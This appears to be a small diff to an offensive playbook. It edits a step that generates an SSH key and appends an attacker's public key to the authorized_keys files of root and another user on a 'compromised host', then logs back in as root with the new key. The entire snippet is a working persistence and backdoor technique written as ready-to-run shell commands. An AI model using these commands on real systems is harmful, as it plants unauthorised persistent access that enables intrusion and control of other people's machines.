@@ -103,7 +103,7 @@ ssh-keygen -t ed25519 -f /tmp/pivot_key -N ""
 
 # Inject public key (on compromised host)
 echo "ssh-ed25519 AAAA...attacker_pubkey..." >> /root/.ssh/authorized_keys
-echo "ssh-ed25519 AAAA...attacker_pubkey..." >> /home/admin/.ssh/authorized_keys
+echo "ssh-ed25519 AAAA...attacker_pubkey..." >> <WORKDIR>/.ssh/authorized_keys
 
 # SSH back in with our key
 ssh -i /tmp/pivot_key root@target
